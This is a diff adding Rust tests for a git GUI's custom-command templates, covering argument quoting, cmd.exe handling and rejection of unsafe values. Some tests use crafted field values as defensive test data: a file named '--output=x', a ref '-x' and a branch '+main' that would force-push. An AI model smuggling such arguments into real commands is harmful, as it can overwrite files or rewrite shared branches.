+        assert_eq!(fill_ref("git log -- ${file}", "main", "--output=x", false).unwrap().args, ["log", "--", "--output=x"]);
+        // A value inside an option of the template is that option's value.
+        assert_eq!(fill_ref("git log --author=${ref}", "-x", "", false).unwrap().args, ["log", "--author=-x"]);
+        // A refspec that starts with "+" forces the update: on a branch named "+main",
+        // `git push origin ${branch}` would force-push main. Push reads refspecs after "--" too.
+        for template in ["git push origin ${branch}", "git push origin -- ${branch}", "git fetch origin \"${branch}:${branch}\""] {
+            let e = fill(template, &vals("/r", "+main", "", "", ""), false).unwrap_err();
+            assert!(e.contains("${branch}") && (e.contains("\"+\"") || e.contains("„+“")) && says_not_run(&e), "{template}: {e}");
+        }
+        assert_eq!(fill_ref("git log -- ./${file}", "main", "+page.svelte", false).unwrap().args, ["log", "--", "./+page.svelte"]);
+        assert_eq!(fill_ref("git log ${ref} -- src/routes/${file}", "v1.2+build", "+page.svelte", false).unwrap().args, ["log", "v1.2+build", "--", "src/routes/+page.svelte"]);
+    }
+
+    /// The confirmation shows `line`, and Run starts the job made from the same `CustomRun`:
+    /// nothing is filled in again in between.
+    #[test]
+    fn a_custom_command_runs_exactly_what_was_shown() {
+        let v = vals("/r", "main", "feature/x-1", "0123abcd", "docs/a b.md");
+        for (template, windows) in [("code \"${file}\" ${ref}", false), ("code \"${file}\" ${ref}", true), ("git log ${ref} -- ${file}", false), ("git log ${ref} -- ${file}", true)] {
+            let r = fill(template, &v, windows).unwrap();
+            let job = r.clone().job();
+            assert_eq!((job.title.as_str(), job.display.as_str(), job.cwd.clone()), ("Test", r.line.as_str(), Some(PathBuf::from("/r"))));
+            assert_eq!((&job.program, &job.args), (&r.program, &r.args));
+            match job.program.as_str() {
+                "sh" => assert_eq!(job.args, ["-c", "code \"docs/a b.md\" feature/x-1"]),
+                "cmd" => assert_eq!(job.args, ["/C", "\"code \"docs/a b.md\" feature/x-1\""]),
+                _ => assert_eq!(job.args, ["log", "feature/x-1", "--", "docs/a b.md"]),
+            }
+            if job.program != "git" {
+                assert_eq!(r.line, "code \"docs/a b.md\" feature/x-1");
+            }
+        }
+    }
+
+    /// On Windows the filled-in line reaches cmd.exe as written: the template's quotes keep a
+    /// path with spaces together (cmd.exe does not know the \" of C programs).
+    #[cfg(windows)]
+    #[test]
+    fn a_windows_shell_command_reaches_cmd_as_written() {
+        let output = |template: &str| {
+            let cc = CustomCmd { name: "Test".into(), command: template.into(), target: 0, confirm: false };
+            let r = custom_run(&cc, &vals(".", "main", "feature/x-1", "", "a b.txt"), PathBuf::from("."), true).unwrap();
+            let j = crate::git::start_job(1, r.job(), eframe::egui::Context::default());
+            let t0 = std::time::Instant::now();
+            while j.state() == crate::git::JobState::Running {
+                assert!(t0.elapsed() < std::time::Duration::from_secs(20), "the command did not end");
+                std::thread::sleep(std::time::Duration::from_millis(10));
+            }
+            assert_eq!(j.state(), crate::git::JobState::Done(0), "{}", j.output());
+            j.output().trim().lines().last().unwrap_or("").to_string()
+        };
+        assert_eq!(output("echo \"${file}\""), "\"a b.txt\"");
+        // The arguments the program gets.
+        assert_eq!(output("\"git\" rev-parse --sq-quote \"${file}\" ${ref}"), "'a b.txt' 'feature/x-1'");
+        // A command that is only the path of a program, with spaces and without quotes, runs
+        // that program.
+        let dir = std::env::temp_dir().join(format!("yagui custom {}", std::process::id()));
+        std::fs::create_dir_all(&dir).unwrap();
+        std::fs::write(dir.join("hello.cmd"), "@echo hello from a folder with spaces\r\n").unwrap();
+        let out = output(&dir.join("hello.cmd").display().to_string());
+        let _ = std::fs::remove_dir_all(&dir);
+        assert_eq!(out, "hello from a folder with spaces");
     }
 }
